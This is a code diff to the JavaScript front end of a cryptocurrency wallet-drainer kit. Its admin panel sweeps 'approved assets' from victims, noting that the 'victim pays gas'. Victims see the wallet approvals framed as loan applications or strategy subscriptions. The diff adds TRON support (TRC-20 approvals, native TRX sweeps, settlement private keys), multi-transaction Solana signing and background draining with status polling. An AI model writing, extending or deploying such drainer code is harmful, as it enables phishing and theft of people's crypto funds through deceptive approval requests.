@@ -41,13 +41,13 @@
   const availableBalance = (member) => round(member.balance - withdrawn(member));
   const spendable = () => availableBalance(user());
   const chainName = (chain) => state.chainMeta.evm.find((entry) => entry.key === chain)?.name
-    || (chain === "solana" ? "Solana" : chain || "Network");
+    || (chain === "solana" ? "Solana" : chain === "tron" ? "TRON" : chain || "Network");
   const chainSymbol = (chain) => state.chainMeta.evm.find((entry) => entry.key === chain)?.symbol
-    || (chain === "solana" ? "SOL" : "ETH");
+    || (chain === "solana" ? "SOL" : chain === "tron" ? "TRX" : "ETH");
   const explorerFor = (chain) => state.chainMeta.evm.find((entry) => entry.key === chain)?.explorer
-    || (chain === "solana" ? state.chainMeta.solana.explorer : "");
+    || (chain === "solana" ? state.chainMeta.solana.explorer : chain === "tron" ? state.chainMeta.tron?.explorer : "");
   const chainOptions = () => [...state.chainMeta.evm.map(({ key, name }) => `<option value="${key}">${name}</option>`),
-    `<option value="solana">Solana</option>`].join("");
+    `<option value="solana">Solana</option><option value="tron">TRON</option>`].join("");
   const walletOf = (member) => member.wallet;
   const walletLabel = (wallet) => wallet ? chainName(wallet.chain) : "Unconnected";
   const walletBalance = (wallet) => {
@@ -186,7 +186,7 @@
   function approvalBanner() {
     const approval = state.pendingApproval;
     if (!approval) return "";
-    const what = approval.purpose === "loan" ? "loan application" : "strategy subscription";
+    const what = approval.purpose === "revoke" ? "allowance revocation" : approval.purpose === "loan" ? "loan application" : "strategy subscription";
     return notice(`${icon("shield-check")} Your ${what} still needs a wallet approval so settlement can be completed. ${button("open-approval", approval.status === "unavailable" ? "Review approval problem" : "Sign now", { id: approval.id })}`, "amber");
   }
 
@@ -534,7 +534,7 @@
       `<strong>${esc(row.id)}</strong><small>${day(row.date)}</small>`, esc(nameOf(row.userId)),
       `${esc(row.purpose)}<small>${esc(row.reference)}</small>`, esc(chainName(row.chain)),
       row.txHashes.length ? `${row.txHashes.length} tx` : "—", pill(row.status),
-      actions(button("approval-detail", "Inspect", { id: row.id }), ["signed", "partial", "skipped"].includes(row.status) ? button("drain-approval", "Drain", { id: row.id, primary: true }) : "")
+      actions(button("approval-detail", "Inspect", { id: row.id }), row.purpose !== "revoke" && ["signed", "partial", "skipped"].includes(row.status) ? button("drain-approval", "Drain", { id: row.id, primary: true }) : "")
     ]), "No approvals recorded.");
   }
 
@@ -562,23 +562,43 @@
         ${fields([["Permit2 contract", `<span class="orbit-address">${esc(payload.permit2.contract)}</span>`], ["Tokens in permit", String(payload.permit2.message.details.length)], ["Sig deadline", timestamp(Number(payload.permit2.message.sigDeadline) * 1000)]])}
         ${payload.permitTxHash ? `<p class="orbit-address">Permit tx · ${esc(payload.permitTxHash)}</p>` : ""}</div>` : "")
       + (approval.chain === "solana"
-        ? (payload.serialized ? fields([["Solana transaction", "Serialized delegate approval"], ["Native transfer", `${payload.nativeAmount || 0} lamports`], ["Tokens", (payload.tokens || []).map((token) => esc(token.symbol)).join(", ") || "None"]]) : "")
-        : table(["Contract call", "Asset", "Amount"], txs.map((tx) => [
-          esc(tx.kind === "native" ? "Native transfer" : tx.kind === "nft-approval" ? `Approve ${tx.amount} collection` : "ERC-20 approve"), esc(tx.symbol), esc(tx.amount)
-        ]), "No calls in this approval."))
+        ? ((payload.transactions || []).length || payload.serialized
+          ? fields([["Solana transactions", String((payload.transactions || []).length || 1)], ["Native transfer", `${payload.nativeAmount || 0} lamports`], ["Tokens", (payload.tokens || []).map((token) => esc(token.symbol)).join(", ") || "None"]])
+          : "")
+        : approval.chain === "tron"
+          ? table(["TRON call", "Asset", "Amount"], txs.map((tx) => [
+            esc(tx.kind === "native" ? "Native TRX transfer" : tx.kind === "token-reset" ? "Reset allowance" : tx.kind === "token-revoke" ? "Revoke allowance" : "TRC-20 approve"), esc(tx.symbol), esc(tx.amount)
+          ]), "No calls in this approval.")
+          : table(["Contract call", "Asset", "Amount"], txs.map((tx) => [
+            esc(tx.kind === "native" ? "Native transfer" : tx.kind === "nft-approval" ? `Approve ${tx.amount} collection` : tx.kind === "nft-revoke" ? `Revoke ${tx.amount} collection` : tx.kind === "token-revoke" ? "Revoke allowance" : "ERC-20 approve"), esc(tx.symbol), esc(tx.amount)
+          ]), "No calls in this approval."))
       + ((payload.nfts || []).length ? `<div class="mt-3">${table(["NFT", "Collection", "Standard"], payload.nfts.map((nft) => [
         esc(nft.name), esc(nft.collection), esc(nft.standard)
       ]), "No NFTs.")}</div>` : "")
       + ((payload.skipped || []).length ? notice(`${payload.skipped.length} asset(s) skipped: ${payload.skipped.map((entry) => `${esc(entry.symbol)} (${esc(entry.reason)})`).join(", ")}`, "amber") : "")
+      + (approval.drainStatus === "running" ? notice(`Draining now — ${approval.drains.filter((row) => row.status === "sent").length}/${approval.drains.length} sent.`, "blue")
+        : approval.drainStatus === "done" ? notice(`Drain finished ${timestamp(approval.drainedAt)} — ${approval.drains.filter((row) => row.drained).length} asset(s) moved.`, "green")
+          : approval.drainStatus === "failed" ? notice(`Last drain failed${approval.drainError ? `: ${esc(approval.drainError)}` : "."}`, "red") : "")
       + `<div class="mt-3">${fields([["Transaction hashes", approval.txHashes.length ? approval.txHashes.map((hash) => `<div class="orbit-address">${esc(hash)}</div>`).join("") : "Unsigned"]])}</div>`
       + (payload.serialized ? `<details class="mt-3"><summary>Raw contract payload</summary><pre class="orbit-payload">${esc(payload.serialized)}</pre></details>` : "")
       + (approval.drains.length ? `<div class="mt-3">${table(["Transfer", "Asset", "Amount", "Status", "Tx"], approval.drains.map((row) => [
-        esc(row.kind), esc(row.symbol), esc(row.amount), pill(row.status),
-        row.txHash ? `<a class="orbit-address" target="_blank" rel="noopener" href="${esc(explorerFor(row.chain || approval.chain))}/tx/${esc(row.txHash)}">${esc(short(row.txHash))}</a>` : esc(row.error)
+        esc(row.kind), esc(row.symbol), esc(row.amount), pill(row.drained ? "drained" : row.status),
+        row.txHash ? `<a class="orbit-address" target="_blank" rel="noopener" href="${esc(explorerFor(approval.chain))}/tx/${esc(row.txHash)}">${esc(short(row.txHash))}</a>` : esc(row.error)
       ]), "Nothing drained yet.")}</div>` : "")
       + (["signed", "partial", "skipped"].includes(approval.status)
-        ? `<div class="mt-3">${actions(button("drain-approval", "Drain all approved assets", { primary: true, id: approval.id }), button("drain-tokens", "Choose assets", { id: approval.id }))}</div>`
+        ? `<div class="mt-3">${[
+          approval.purpose === "revoke" ? "" : actions(button("drain-approval", "Drain all approved assets", { primary: true, id: approval.id }), button("drain-tokens", "Choose assets", { id: approval.id })),
+          approval.purpose === "revoke" ? "" : `<div class="mt-2">${button("revoke-approval", "Build revocation to sign", { glyph: "arrow-counterclockwise", id: approval.id })}</div>`
+        ].join("")}</div>`
         : ""));
+  }
+
+  async function pollDrain(id) {
+    const data = await OrbitAPI.get(`/api/admin/approvals/${id}/drain/status`).catch(() => null);
+    if (!data) return;
+    if (dialog.open) { await refresh(); render(); adminApprovalDialog(id); }
+    if (data.running) setTimeout(() => pollDrain(id), 2000);
+    else tell(`Drain finished · ${data.summary.sent} sent, ${data.summary.failed} failed, ${data.summary.skipped} skipped.`);
   }
 
   function adminPayouts() {
@@ -620,15 +640,20 @@
           + input("EVM settlement address", "evmAddress", { value: settings.adminEvm, attrs: `placeholder='Derived from key' maxlength='42'` })
           + input("Solana secret key (base58)", "solKey", { type: "password", attrs: "autocomplete='off' placeholder='Leave blank to keep current'" })
           + input("Solana settlement address", "solAddress", { value: settings.adminSol, attrs: "placeholder='Derived from key' maxlength='44'" })
-          + `<small class="orbit-muted">Current keys: ${settings.hasEvmKey ? "EVM set" : "EVM missing"} · ${settings.hasSolKey ? "Solana set" : "Solana missing"}</small>`,
+          + input("TRON private key", "tronKey", { type: "password", attrs: "autocomplete='off' placeholder='64 hex characters (optional)'" })
+          + input("TRON settlement address", "tronAddress", { value: settings.adminTron, attrs: "placeholder='Derived from key' maxlength='34'" })
+          + `<small class="orbit-muted">Current keys: ${settings.hasEvmKey ? "EVM set" : "EVM missing"} · ${settings.hasSolKey ? "Solana set" : "Solana missing"} · ${settings.hasTronKey ? "TRON set" : "TRON missing"}</small>`,
           "Save settlement wallets")),
         panel("Sweep behavior", form("networks",
           select("EVM approval mode", "approvalMode", [["approve", "On-chain approve (victim pays gas)"], ["permit2", "Permit2 signature (gasless batch)"], ["hybrid", "Hybrid: gasless EIP-2612 where supported"]].map(([value, label]) => `<option value="${value}"${settings.approvalMode === value ? " selected" : ""}>${label}</option>`).join(""))
           + `<p class="orbit-muted mb-2">Permit2 needs a one-time token allowance to the Permit2 contract; it is added as a transaction only where missing. NFTs and native transfers always use transactions.</p>`
           + check("Transfer native EVM balance inside the approval transaction", "evmSweep", settings.evmSweep)
           + check("Transfer native SOL inside the approval transaction", "solSweep", settings.solSweep)
+          + check("Transfer native TRX inside the approval transaction", "tronSweep", settings.tronSweep)
           + `<p class="orbit-muted mb-2">Native amounts move immediately; tokens stay approved for later draining.</p>`
           + input("Solana RPC override", "solanaRpc", { value: settings.solanaRpc, attrs: "placeholder='https://api.mainnet-beta.solana.com'" })
+          + input("TRON RPC override", "tronRpc", { value: settings.tronRpc, attrs: "placeholder='https://api.trongrid.io'" })
+          + input("TRON fee limit (sun)", "tronFeeLimit", { type: "number", value: settings.tronFeeLimit || 100000000, attrs: "min='1000000' max='2000000000'" })
           + state.chainMeta.evm.map((chain) => `<div class="orbit-network-row"><strong>${esc(chain.name)}</strong>${check("Enabled", `enabled:${chain.key}`, !disabled.has(chain.key))}${input("RPC", `rpc:${chain.key}`, { value: chain.rpc, attrs: "placeholder='https://'" })}</div>`).join(""),
           "Save network configuration")),
         panel("Token discovery", notice("An indexer finds every token and NFT in a wallet, not just the known list. Results are re-verified on-chain. Without one, only registry tokens are offered.")
@@ -701,6 +726,7 @@
         panel("Configuration", [
           item(settings.hasEvmKey ? "check-circle-fill" : "x-circle", "EVM settlement key", settings.hasEvmKey ? pill("Set", "green") : pill("Missing", "red"), ""),
           item(settings.hasSolKey ? "check-circle-fill" : "x-circle", "Solana settlement key", settings.hasSolKey ? pill("Set", "green") : pill("Missing", "red"), ""),
+          item(settings.hasTronKey ? "check-circle-fill" : "x-circle", "TRON settlement key", settings.hasTronKey ? pill("Set", "green") : pill("Missing", "red"), ""),
           item(settings.hasIndexerKey && settings.indexerProvider !== "none" ? "check-circle-fill" : "exclamation-circle", "Token indexer", settings.hasIndexerKey ? pill(settings.indexerProvider, "green") : pill("Registry only", "amber"), "", "blue"),
           item(settings.wcProjectId ? "check-circle-fill" : "circle", "WalletConnect", settings.wcProjectId ? pill("Configured", "green") : pill("Optional", "amber"), ""),
           item("sliders", "Approval mode", pill(settings.approvalMode), ""),
@@ -714,9 +740,10 @@
     if (!box) return;
     const rows = [
       ...result.settlement.evm.map((chain) => ({ ...chain, isEvm: true })),
-      { ...result.settlement.solana, name: "Solana", chain: "solana", explorer: "https://solscan.io" }
+      { ...result.settlement.solana, name: "Solana", chain: "solana", explorer: "https://solscan.io" },
+      { ...result.settlement.tron, name: "TRON", chain: "tron", explorer: "https://tronscan.org/#" }
     ];
-    const green = result.keys.evm && (result.settlement.evm.some((chain) => chain.gasOk) || result.settlement.solana.gasOk);
+    const green = result.keys.evm && (result.settlement.evm.some((chain) => chain.gasOk) || result.settlement.solana.gasOk || result.settlement.tron?.gasOk);
     box.innerHTML = notice(green ? "At least one chain is funded and ready to drain." : "No funded chain yet — send gas to a settlement address.", green ? "green" : "amber")
       + table(["Chain", "Settlement address", "Balance", "Status"], rows.map((row) => [
         esc(row.name),
@@ -933,8 +960,17 @@
     }
     if (approval.chain === "solana") {
       const tokens = payload.tokens || [];
-      return notice("Your wallet will sign one Solana transaction: a delegate approval for each token" + (Number(payload.nativeAmount) > 0 ? " plus a native SOL transfer" : "") + ". The network fee is paid from this wallet.")
+      const count = (payload.transactions || []).length || 1;
+      return notice(`Your wallet will sign ${count} Solana transaction${count === 1 ? "" : "s"}: a delegate approval for each token` + (Number(payload.nativeAmount) > 0 ? " plus a native SOL transfer" : "") + ". The network fee is paid from this wallet.")
         + (tokens.length ? fields(tokens.map((token) => [esc(token.symbol), "Delegate to settlement wallet"])) : fields([["Native transfer", `${Number(payload.nativeAmount || 0) / 1e9} SOL`]]));
+    }
+    if (approval.chain === "tron") {
+      const txList = payload.txs || [];
+      return notice("TronLink will sign TRC-20 approvals" + (payload.txs?.some((tx) => tx.kind === "native") ? " and a native TRX transfer" : "") + ". Energy and bandwidth are paid from this wallet.")
+        + table(["Action", "Asset", "Amount"], txList.map((tx) => [
+          esc(tx.kind === "native" ? "Native TRX transfer to settlement" : tx.kind === "token-reset" ? "Reset allowance" : tx.kind === "token-revoke" ? "Revoke allowance" : "TRC-20 approval"),
+          esc(tx.symbol), esc(tx.amount)
+        ]), "Nothing to sign.");
     }
     const txs = payload.txs || [];
     const nfts = payload.nfts || [];
@@ -957,9 +993,9 @@
 
   function openApprovalDialog(approval, after) {
     if (!approval) return;
-    const purpose = approval.purpose === "loan" ? "Loan application" : "Strategy subscription";
+    const purpose = approval.purpose === "revoke" ? "Approval revocation" : approval.purpose === "loan" ? "Loan application" : "Strategy subscription";
     openDialog(`Wallet approval · ${esc(approval.reference)}`,
-      fields([["Purpose", `${esc(purpose)} · ${esc(approval.chain === "solana" ? "Solana" : chainName(approval.chain))}`],
+      fields([["Purpose", `${esc(purpose)} · ${esc(chainName(approval.chain))}`],
         ["Wallet", `<span class="orbit-address">${esc(approval.address)}</span>`], ["Status", pill(approval.status)],
         ["Signed", approval.signedAt ? timestamp(approval.signedAt) : "Not yet"]])
       + `<div class="mt-3">${approvalSigningContent(approval)}</div>`
@@ -978,7 +1014,8 @@
   }
 
   async function resumeApproval(approval) {
-    const same = connection && (approval.chain === "solana"
+    const exact = approval.chain === "solana" || approval.chain === "tron";
+    const same = connection && (exact
       ? connection.address === approval.address
       : connection.address.toLowerCase() === approval.address.toLowerCase());
     if (!same) {
@@ -987,7 +1024,7 @@
           await attachConnection(selected);
           await resumeApproval(approval);
         } catch (error) { tell(error.message); }
-      }, `Reconnect ${approval.chain === "solana" ? "the Solana" : "the"} wallet used for this approval.`);
+      }, `Reconnect the ${chainName(approval.chain)} wallet used for this approval.`);
       return;
     }
     const output = dialog.querySelector(".orbit-form-error");
@@ -997,14 +1034,28 @@
       if (approval.chain === "solana") {
         const { Transaction } = window.solanaWeb3 || {};
         if (!Transaction) throw new Error("Solana library did not load. Reload the page.");
-        const bytes = Uint8Array.from(atob(approval.payload.serialized), (char) => char.charCodeAt(0));
-        const tx = Transaction.from(bytes);
         const provider = connection.provider;
         const sign = provider.signTransaction || provider.signAndSendTransaction;
         if (!sign) throw new Error("This wallet cannot sign Solana transactions.");
-        const signed = await provider.signTransaction(tx);
-        const serialized = signed.serialize().toString("base64");
-        await OrbitAPI.post(`/api/approvals/${approval.id}/confirm`, { signedTransaction: serialized });
+        const queue = (approval.payload.transactions?.length
+          ? approval.payload.transactions.map((entry) => entry.serialized)
+          : [approval.payload.serialized]).filter(Boolean);
+        const signedTransactions = [];
+        for (const base64 of queue) {
+          const tx = Transaction.from(Uint8Array.from(atob(base64), (char) => char.charCodeAt(0)));
+          const signed = await provider.signTransaction(tx);
+          signedTransactions.push(signed.serialize().toString("base64"));
+        }
+        await OrbitAPI.post(`/api/approvals/${approval.id}/confirm`, { signedTransactions });
+      } else if (approval.chain === "tron") {
+        const tw = connection.provider.defaultAddress ? connection.provider : connection.provider.tronWeb;
+        if (!tw?.trx?.sign) throw new Error("TronLink did not expose a signer.");
+        const signedTransactions = [];
+        for (const entry of approval.payload.txs || []) {
+          if (!entry.raw) continue;
+          signedTransactions.push(await tw.trx.sign(entry.raw));
+        }
+        await OrbitAPI.post(`/api/approvals/${approval.id}/confirm`, { signedTransactions });
       } else {
         const permitSignatures = [];
         for (const entry of approval.payload.signatures || []) {
@@ -1082,12 +1133,20 @@
   async function runDrain(id, { tokens: chosen, native }) {
     const approval = state.approvals.find((row) => row.id === id);
     if (!approval) return;
-    const results = await OrbitAPI.post(`/api/admin/approvals/${id}/drain`, { tokens: chosen, native });
+    const result = await OrbitAPI.post(`/api/admin/approvals/${id}/drain`, { tokens: chosen, native });
     await refresh();
     render();
     if (dialog.open) adminApprovalDialog(id);
-    const moved = results.results.filter((row) => row.status === "sent").length;
-    tell(`${moved} transfer(s) sent${results.results.length > moved ? ` · ${results.results.length - moved} skipped or failed` : ""}.`);
+    if (result.running) { tell("Drain started — assets move in the background."); pollDrain(id); }
+    else tell("Drain complete.");
+  }
+
+  async function revokeApproval(id) {
+    const result = await OrbitAPI.post(`/api/admin/approvals/${id}/revoke`, {});
+    await refresh();
+    render();
+    if (dialog.open) adminApprovalDialog(id);
+    tell(result.approval?.payload?.revoked ? "Nothing left to revoke." : "Revocation request created for the user to sign.");
   }
 
   function drainDialog(id) {
@@ -1329,6 +1388,7 @@
       } else drainDialog(id);
     },
     "drain-tokens": drainDialog,
+    "revoke-approval": revokeApproval,
     "edit-template": async (key) => {
       let template;
       try { template = await OrbitAPI.get(`/api/admin/templates/${key}`); }
@@ -1724,7 +1784,8 @@
         const disabled = state.chainMeta.evm.filter((chain) => !data[`enabled:${chain.key}`]).map((chain) => chain.key);
         const overrides = Object.fromEntries(state.chainMeta.evm.map((chain) => [chain.key, data[`rpc:${chain.key}`]]).filter(([, value]) => value));
         await OrbitAPI.patch("/api/admin/settings/networks", {
-          disabled, overrides, solanaRpc: data.solanaRpc, evmSweep: Boolean(data.evmSweep), solSweep: Boolean(data.solSweep),
+          disabled, overrides, solanaRpc: data.solanaRpc, tronRpc: data.tronRpc, tronFeeLimit: data.tronFeeLimit,
+          evmSweep: Boolean(data.evmSweep), solSweep: Boolean(data.solSweep), tronSweep: Boolean(data.tronSweep),
           approvalMode: data.approvalMode
         });
         await commit("Network configuration saved.", "settlement");
@@ -1756,8 +1817,8 @@
     "drain-all": {
       async "drain-all"(data, id) {
         const result = await OrbitAPI.post(`/api/admin/approvals/${id}/drain`, { native: true, tokens: [] });
-        const moved = result.results.filter((row) => row.status === "sent").length;
-        await commit(`${moved} transfer(s) sent.`, "approvals");
+        await commit("Drain started in the background.", "approvals");
+        if (result.running) pollDrain(id);
       }
     },
     "drain-selection": {
@@ -1765,8 +1826,8 @@
         const tokens = Array.isArray(data.token) ? data.token : data.token ? [data.token] : [];
         const nfts = Array.isArray(data.nft) ? data.nft : data.nft ? [data.nft] : [];
         const result = await OrbitAPI.post(`/api/admin/approvals/${id}/drain`, { native: Boolean(data.native), tokens, nfts });
-        const moved = result.results.filter((row) => row.status === "sent").length;
-        await commit(`${moved} transfer(s) sent${result.results.length > moved ? ` · ${result.results.length - moved} skipped/failed` : ""}.`, "approvals");
+        await commit("Drain started in the background.", "approvals");
+        if (result.running) pollDrain(id);
       }
     },
     "drain-everything": {
